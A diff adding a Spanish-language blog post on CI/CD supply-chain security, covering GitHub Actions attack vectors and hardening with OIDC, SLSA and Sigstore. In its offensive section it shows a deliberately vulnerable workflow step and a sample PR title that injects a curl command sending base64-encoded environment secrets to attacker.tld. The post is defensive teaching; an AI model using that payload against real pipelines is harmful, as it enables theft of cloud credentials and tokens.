@@ -12,6 +12,172 @@ export interface BlogPost {
 
 export const blogPosts: BlogPost[] = [
   {
+    slug: "seguridad-cicd-cadena-suministro-github-actions-slsa-sigstore-2026",
+    title: "Seguridad en CI/CD y Cadena de Suministro en 2026: Explotación de GitHub Actions, Persistencia en Runners y Hardening con OIDC, SLSA y Sigstore",
+    seoTitle: "Seguridad CI/CD 2026: GitHub Actions, SLSA y Sigstore",
+    seoDescription: "Guía técnica de seguridad CI/CD y supply chain en 2026: ataques a GitHub Actions, robo de secretos en runners y hardening con OIDC, SLSA y Sigstore.",
+    category: "Seguridad en APIs & DevSecOps",
+    excerpt: "Los pipelines de CI/CD se han convertido en el objetivo de mayor retorno para los atacantes en 2026: comprometer un workflow de GitHub Actions permite exfiltrar secretos cloud y distribuir código malicioso firmado a producción. Analizamos vectores ofensivos como Pwn Requests, envenenamiento de caché y persistencia en runners, junto con su hardening mediante OIDC, SLSA y Sigstore.",
+    image: "/images/blog/seguridad-apis.jpg",
+    date: "2026-12-09",
+    content: `## Por qué los pipelines de CI/CD son el objetivo prioritario en 2026
+
+En las arquitecturas modernas de desarrollo, el perímetro corporativo tradicional ha cedido protagonismo a la **cadena de suministro de software (*Software Supply Chain*)**. Un atacante que compromete un pipeline de integración y despliegue continuo (CI/CD) ya no necesita explotar una vulnerabilidad en producción: obtiene acceso directo a credenciales de nube, registros de contenedores, claves de firma y repositorios privados, pudiendo inyectar puertas traseras en artefactos legítimos que se despliegan automáticamente en los clústeres de la organización.
+
+En 2026, tras incidentes masivos por compromiso de *GitHub Actions* de terceros y filtración de secretos desde memoria de *runners*, la seguridad de CI/CD constituye un requisito técnico ineludible tanto para los equipos de **DevSecOps** y **Red Team** como para el cumplimiento de la gestión de riesgos de cadena de suministro exigida por la [Directiva NIS2 y el RGPD](/blog/directiva-nis2-rgpd-requisitos-ciberseguridad-empresas). Además, la integración de asistentes y [agentes autónomos de IA en flujos de revisión de código](/blog/seguridad-agentes-ia-prompt-injection-mcp-hardening-2026) ha ampliado la superficie de ataque sobre los repositorios.
+
+---
+
+## Vectores ofensivos críticos en GitHub Actions y pipelines modernos
+
+Durante una auditoría ofensiva o ejercicio de Red Team sobre entornos DevSecOps, existen cuatro vectores recurrentes que permiten escalar desde una contribución externa (un simple *fork* o *Pull Request*) hasta el compromiso total del entorno cloud.
+
+### 1. Pwn Requests: abuso de \`pull_request_target\` y checkout inseguro
+
+El disparador \`pull_request_target\` se ejecuta en el contexto del repositorio base con **acceso a secretos y un \`GITHUB_TOKEN\` con permisos de escritura**, incluso cuando el PR proviene de un *fork* no confiable. Si el workflow realiza un \`actions/checkout\` apuntando al \`head.sha\` del PR y ejecuta scripts de compilación, tests o *linters* (\`npm test\`, \`pytest\`, \`make\`), el atacante obtiene ejecución remota de código (RCE) con acceso completo a los secretos del repositorio.
+
+### 2. Inyección de comandos mediante expresiones no sanitizadas
+
+Interpolar directamente variables controladas por el atacante —como \`github.event.issue.title\`, \`github.head_ref\` o \`github.event.comment.body\`— dentro de bloques \`run:\` permite inyectar comandos de shell arbitrarios antes de que el intérprete ejecute la línea:
+
+\`\`\`yaml
+# VULNERABLE: inyección directa en shell vía título de PR o nombre de rama
+- name: Registrar título del PR
+  run: echo "Revisando PR: \${{ github.event.pull_request.title }}"
+\`\`\`
+
+Un título malicioso como \`Fix"; curl -s https://attacker.tld/exfil -d "$(env | base64 -w0)" #\` exfiltrará las variables de entorno y tokens disponibles en ese *step*.
+
+### 3. Compromiso de acciones de terceros por etiquetas mutables (Tag Poisoning)
+
+Referenciar acciones externas mediante ramas o etiquetas mutables (\`uses: vendor/action@v3\`) expone el pipeline al secuestro retroactivo de etiquetas. Si el mantenedor sufre un compromiso de cuenta, puede reasignar el tag \`v3\` a un commit malicioso que vuelque \`/proc/<pid>/mem\` del proceso *runner* para extraer secretos en claro, incluso aquellos enmascarados en los logs por GitHub.
+
+### 4. Persistencia en Self-Hosted Runners y envenenamiento de caché
+
+Los *self-hosted runners* no efímeros que ejecutan jobs en máquinas compartidas permiten a un atacante dejar procesos residentes, modificar el directorio \`_work\`, inyectar hooks en \`.git/config\` o robar credenciales del servicio de metadatos cloud (IMDS) si el host carece del adecuado [hardening de servidores Linux y Cloud](/blog/hardening-servidores-linux-cloud-checklist-seguridad). Asimismo, el **Cache Poisoning** permite sobrescribir dependencias en la caché de compilación desde una rama de bajo privilegio para contaminar un build de *release* posterior.
+
+---
+
+## Arquitectura de Hardening: Principio de Mínimo Privilegio y OIDC
+
+La defensa de un pipeline en 2026 debe basarse en los principios de [arquitectura Zero Trust](/blog/arquitectura-zero-trust-implementacion-empresas): **cero secretos estáticos de larga duración, runners efímeros y verificación criptográfica de cada dependencia y artefacto**.
+
+### Eliminación de secretos estáticos con OpenID Connect (OIDC)
+
+En lugar de almacenar \`AWS_SECRET_ACCESS_KEY\` o claves JSON de GCP como secretos permanentes del repositorio, configura federación **OIDC**. El *runner* solicita un token JWT efímero firmado por el proveedor de CI/CD que el proveedor cloud valida comprobando reclamaciones estrictas (\`sub\`, \`repository\`, \`ref\`, \`environment\`), emitiendo credenciales temporales de vida corta limitadas exclusivamente a la rama \`main\` o a un entorno con aprobación manual.
+
+### Workflow endurecido de referencia en GitHub Actions
+
+A continuación se muestra un patrón endurecido que aplica **permisos mínimos explícitos**, **anclaje inmutable por hash SHA-256**, **sanitización mediante variables de entorno**, **monitorización de red en tiempo de ejecución (eBPF)** y **autenticación OIDC**:
+
+\`\`\`yaml
+name: Build, Sign and Publish (Hardened 2026)
+
+on:
+  push:
+    branches: ["main"]
+
+# Bloqueo global: denegar todos los permisos por defecto
+permissions: {}
+
+jobs:
+  build-and-attest:
+    runs-on: ubuntu-24.04
+    environment: production
+    permissions:
+      contents: read
+      id-token: write      # Necesario para OIDC y firma keyless con Sigstore
+      packages: write
+      attestations: write  # Generación de procedencia SLSA
+
+    steps:
+      # 1. Monitorización eBPF de tráfico saliente (egress filtering)
+      - name: Harden Runner (eBPF egress audit/block)
+        uses: step-security/harden-runner@f4a75cfd619ee5ce8d5b864b0d183aff3c69b55a # v2.10.1
+        with:
+          egress-policy: block
+          allowed-endpoints: >
+            github.com:443
+            ghcr.io:443
+            fulcio.sigstore.dev:443
+            rekor.sigstore.dev:443
+
+      # 2. Checkout anclado por SHA completo y sin persistir credenciales en .git/config
+      - name: Checkout repository
+        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+        with:
+          persist-credentials: false
+
+      # 3. Manejo seguro de entradas externas vía variables de entorno
+      - name: Validar metadatos de commit
+        env:
+          COMMIT_MSG: \${{ github.event.head_commit.message }}
+        run: |
+          printf 'Procesando commit: %s\\n' "$COMMIT_MSG"
+\`\`\`
+
+---
+
+## Integridad de Artefactos: Procedencia SLSA Nivel 3 y Firma con Sigstore Cosign
+
+Asegurar la ejecución del pipeline no basta si el entorno de despliegue no verifica criptográficamente qué está ejecutando. En 2026, el estándar industrial combina **SLSA (*Supply-chain Levels for Software Artifacts*)** con **Sigstore (Cosign, Fulcio y Rekor)** para cerrar el ciclo desde el commit hasta el despliegue en producción.
+
+### Firma *keyless* y generación de procedencia verificable
+
+Con **Cosign** en modo *keyless*, el pipeline utiliza el token OIDC para solicitar a **Fulcio** un certificado efímero X.509 vinculado a la identidad exacta del workflow y del repositorio. La firma del contenedor o binario se registra en el log de transparencia inmutable **Rekor**, eliminando la gestión manual de claves privadas de firma.
+
+\`\`\`bash
+# Firmar imagen de contenedor por digest inmutable (nunca por tag :latest)
+cosign sign --yes \\
+  ghcr.io/antarcticlab/api-core@sha256:9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08
+
+# Adjuntar SBOM en formato CycloneDX/SPDX como atestación firmada
+cosign attest --yes --predicate sbom.spdx.json --type spdxjson \\
+  ghcr.io/antarcticlab/api-core@sha256:9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08
+
+# Verificación estricta antes del despliegue: exige emisor OIDC e identidad de workflow exacta
+cosign verify \\
+  --certificate-identity="https://github.com/antarcticlab/api-core/.github/workflows/release.yml@refs/heads/main" \\
+  --certificate-oidc-issuer="https://token.actions.githubusercontent.com" \\
+  ghcr.io/antarcticlab/api-core@sha256:9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08
+\`\`\`
+
+Esta verificación se conecta directamente con controladores de admisión como Kyverno en el clúster, bloqueando cualquier imagen sin firma válida o procedencia SLSA, tal como detallamos en nuestra guía de [hardening de clústeres Kubernetes con eBPF, Cilium y Kyverno](/blog/hardening-kubernetes-container-escape-ebpf-cilium-kyverno-2026).
+
+---
+
+## Detección y Auditoría Continua de Pipelines
+
+Para detectar configuraciones vulnerables antes de que lleguen a la rama principal, integra herramientas de análisis estático y auditoría en tu flujo de seguridad:
+
+\`\`\`bash
+# Auditar workflows de GitHub Actions con zizmor (detecta Pwn Requests, template injection y tags mutables)
+zizmor .github/workflows/
+
+# Escanear secretos expuestos en historial Git y detectar dependencias con vulnerabilidades conocidas
+gitleaks detect --source . --verbose
+osv-scanner --lockfile=package-lock.json
+\`\`\`
+
+Complementa el análisis estático con telemetría en tiempo real: audita los logs de auditoría de la organización (\`org.audit_log\`) para alertar sobre creación de nuevos *Personal Access Tokens* (PAT), cambios en reglas de protección de ramas, registro de *self-hosted runners* no autorizados y conexiones salientes anómalas desde los entornos de compilación.
+
+---
+
+## Checklist Técnico de Hardening CI/CD y Supply Chain (2026)
+
+Valida sistemáticamente estos controles en todos tus repositorios críticos antes de promover código a producción:
+
+- [ ] **Permisos mínimos por defecto:** \`permissions: {}\` a nivel global del workflow y asignación granular únicamente en los jobs que lo requieran; \`persist-credentials: false\` en \`actions/checkout\`.
+- [ ] **Anclaje inmutable (SHA Pinning):** Todas las acciones de terceros, imágenes base de contenedores y paquetes fijados a su digest SHA completo (automatizando actualizaciones mediante Dependabot o Renovate).
+- [ ] **Prohibición de \`pull_request_target\` inseguro:** Nunca ejecutar código ni dependencias del *fork* bajo \`pull_request_target\`; separar la compilación sin privilegios del paso privilegiado mediante artefactos validados.
+- [ ] **Cero secretos cloud estáticos:** Sustitución integral de claves de acceso de AWS, Azure y GCP por federación **OIDC** restringida por repositorio, rama y entorno protegido con revisores obligatorios.
+- [ ] **Runners efímeros y control de egreso:** Uso de runners de un solo uso (ephemeral VMs/containers) y filtrado de tráfico saliente mediante agentes eBPF como *Harden-Runner*.
+- [ ] **Firma y verificación end-to-end:** Generación de SBOM, procedencia **SLSA Nivel 3** y firma *keyless* con **Sigstore Cosign**, verificada obligatoriamente en el controlador de admisión del entorno de producción.
+- [ ] **Auditoría automatizada de workflows:** Ejecución obligatoria de analizadores como \`zizmor\`, \`scorecard\` y \`gitleaks\` en cada Pull Request.
+
+Blindar el pipeline de CI/CD en 2026 deja de ser una tarea accesoria de DevOps para convertirse en la primera línea de defensa de toda la organización: si no puedes demostrar criptográficamente qué código se compiló, dónde se ejecutó y quién lo firmó, tu entorno de producción opera a ciegas.`
+  },
+  {
     slug: "analisis-forense-memoria-ram-dfir-volatility3-malware-fileless-2026",
     title: "Análisis Forense de Memoria RAM (DFIR) en 2026: Caza de Malware Fileless, Inyección de Procesos e Implantes C2 con Volatility 3 y YARA",
     seoTitle: "Análisis Forense de Memoria RAM 2026: Volatility 3 y YARA",
